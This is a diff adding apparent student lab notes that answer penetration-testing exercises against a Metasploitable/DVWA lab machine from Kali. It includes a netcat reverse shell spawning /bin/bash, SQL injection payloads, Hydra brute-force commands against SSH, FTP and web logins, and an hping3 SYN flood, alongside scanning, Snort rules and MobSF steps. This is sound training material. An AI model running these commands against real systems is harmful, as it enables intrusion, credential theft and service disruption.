@@ -1,0 +1,85 @@
+Q Perform reconnaissanceance of the given target using *Nmap Identify the operating system, open ports, running services, and possible vulnerabilities.?
+->Check Target                                   ping <metasploite ip>
+-> For Active Port                              nmap <metasploite IP>
+->For service and version 			nmap -sV <metasploite IP>
+->For operating System				sudo nmap -O <Metasploit IP>
+->for more Aggresive Scan			sudo nmap -A <metasploite IP>
+->for indentify Vulnerablity			sudo nmap --script vuln <metasploite ip>
+
+Q Use netcat to take control of Metasploit machine from Kali to simulate a Trojan attack.?
+-> on kali machine                                    nc -lvp 4444
+-> on Metasploit machine 	       		      nc <Kali ip> 4444
+-> type commands on kali --------------->             it will be  shown on metasploite 
+-> for execution on commands on metasploite          nc <kali IP> 4444 -e /bin/bash
+
+Q Use *Burp Suite* to intercept an HTTP request, modify one parameter, forward the request, and explain the server's response?
+-> on Terminal -> burpsuite
+-> Go to proxy Tab -> click on intercepter button to on
+-> Go to firefox -> settings -> Network Settings -> click on Manual Proxy Setup -> give ip as 127.0.0.1 & port as 8080 -> click on ok
+-> off intercepter and on firefox type http://<ip of metasploite>/dvwa/php.login ---------> it will show login page of dvwa -> login with admin & password -> and go to burpsuite -> check for post request -> Forwad it if not visible -> OR check in http History
+-> Right Click on POST request -> send to repeater -> open repeater -> modify password line with username=admin' OR '1'='1&password=abc&Login=Login -> and then click on send button -> Check the Response
+
+Q Demonstrate an *SQL Injection* attack on the provided vulnerable web application and retrieve hidden records from the database?
+-> on kali -> FireFox -> http://<ip of metasploit>/dvwa -> login as admin and password -> on left bottom -> select security -> select Low and submit -> chose sql injection on left bar -> in input box type 1 and submit -> in same box type 1' OR 1=1 # -> you will able to see some records
+
+Q Demonstrate a *Reflected XSS* attack on the vulnerable web application and explain how the attack can be prevented?
+-> on kali -> FireFox -> http://<ip of metasploit>/dvwa -> login as admin and password -> on left bottom -> select security -> select Low and submit -> select xss option -> Fill The Box with test and my be there will be any kind of script given -> submit -> observe it below submit button
+
+Q Capture HTTP traffic using *Wireshark* while accessing the web application. Identify important HTTP headers and authentication information?
+-> on kali -> open terminal -> wireshark -> select eth0 -> go on firefox -> search for http://localhost/dvwa -> make login -> go to wireshark -> apply filter of http -> check the packet
+
+Q Perform a vulnerability assessment of the target using *OWASp ZAP*, Categorize the vulnerabilities based on severity and recommend mitigations?
+-> on kali Terminal -> zaproxy -> Automate scan -> put http://<metasploite IP>/dvwa -> Attack -> on firefox -> settings -> proxy -> Manul configuration -> 127.0.0.1 8080 -> ok -> Browse localhost OR <ip of metasploit>/dvwa -> login -> dvwa Security LOw -> Go back to zaproxy -> Leftside localhost visible -> click on it -> attack -> active scan -> go to alert at bottom -> check for high low and other things.
+
+Q can the given web server using *Nikto* and explain the security issues reported?
+ -> nikto -h http://<ip of metasploite>
+
+Q  password cracking using *John the Ripper with the password has methodology?
+-> open terminal -> type echo -n "password123" | md5sum (hash will be generated) -> nano hash.txt (store the hash value you have got in file -> type john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt -> john --show hash.txt      (john --list=formats)
+
+Q perform a dictionary attack using *Hydra* against the provided login service and report the recovered credentials?
+-> hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://<target-ip>
+-> hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://<target-ip>
+-> hydra -l admin -P /usr/share/wordlists/rockyou.txt 192.168.1.155 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:S=Logout"
+->hydra -l admin -P /usr/share/wordlists/rockyou.txt 192.168.1.155 http-get-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:S=Logout"
+-> hydra -l admin -P rockyou.txt ssh://<target-ip> -o result.txt (save the output)
+
+Q perform *DNS reconnaissance* and *DNS enumeration* of the supplied target using Kali tools?
+-> nslookup example.com
+-> dig example.com
+-> dig example.com A --------------> (want A record Details) ----------> Give Accordingly
+-> dig -x IP ( For reverse Zone)
+-> host example.com
+-> host -t mx example.com --------------> (for mx record ) -----------------> Give Accordingly
+-> dnsrecon -d example.com -----------------> dnsenume example.com
+
+Q Perform *banner grabbing* and operating system fingerprinting of the target using appropriate Kali tools?
+-> curl -I <Metasploit IP>/// nc <Metasploit IP> 80 -> nmap -sV 192.168.1.9 -> nmap -O 192.168.1.9 -> nmap -A 192.168.1.9
+
+Q Perform *SMB/NetBIOS enumeration* of the target using suitable Kali tools and summarize the information discovered?
+-> nmap -p 139,445 --script smb-os-discovery <Metasploit IP>
+-> nmap -p 445 --script smb-enum-shares <Metasploit IP>
+-> nmap -p 445 --script smb-enum-users <Metasploit IP>
+
+Q Capture network packets using *Wireshark* during an *Nmap Scan* and identify the packets involved in the TCP three-way?
+-> open wireshark -> select appropriate adapter -> apply Filter of tcp -> then on kali terminal type nmap -sT -p 80 <metasploite IP> -> and check on wireshark of SYN->SYNACK-> ACK-> RET packets.
+
+Q SYN Flood* attack against the supplied local test server using hping3* and observe its effect using wireshark?
+->  open wireshark -> select appropriate adapter -> apply Filter of tcp -> then on kali terminal type sudo hping3 -S -p 80 --flood <Metasploit IP> -> check on wireshark all syn packets will flood 
+
+Q Configure *Snort* to detect a port scan or ICMP traffic. Generate the traffic and demonstrate that the alert is successfully triggered?
+-> on kali sudo apt install snort -y -> Identify adapter by ip a -> write a rule sudo nano intefaces.rules -> nano interface.rules -> alert icmp any any -> any any (msg:"ICMP Packet Detected"; sid:10000001; rev:1;) -> save -> type sudo snort -R interface.rules -i eth0 -A alert_fast -> from other terminal check by ping 8.8.8.8 -> nano http.rules -> write alert tcp any any-> any 80 (msg:"HTTP Packets Detected"; sid:1000000001; rev:1;) -> save -> sudo snort -R http.rules -i eth0 -A alert_fast -> and then curl google.com -> check packets
+
+Q Perform static analysis of the supplied suspicious executable using Linux utilities such as *file, **strings, **sha256sum, and **readelf*. Identify indicators of compromise?
+->first on kali terminal -> type file eicher.txt -> string eicher.txt -> sha256sum eicher.txt -> readelf eicher.txt 
+
+Q 21. Analyse the supplied Android APK using *MobSF*. Identify at least five security vulnerabilities, assign severity, and recommend appropriate countermeasures?
+-> git clone https://github.com/MobSF/Mobile-Security-Framework-MobSF.git
+cd Mobile-Security-Framework-MobSF
+./run.sh -> http://127.0.0.1:8000 -> Drag and drop vulnerable file
+
+Q Compare the *Static Analysis* and *Dynamic Analysis* reports generated by *MobSF* for the supplied APK. Summarize the important findings?
+-> Do the same as above it will show every thing
+
+Q Generate a professional security assessment report using *MobsF* for the supplied APK. Summarize the Top 10 findings and recommend suitable mitigations?
+-> it will be generated on mobsf interface itself
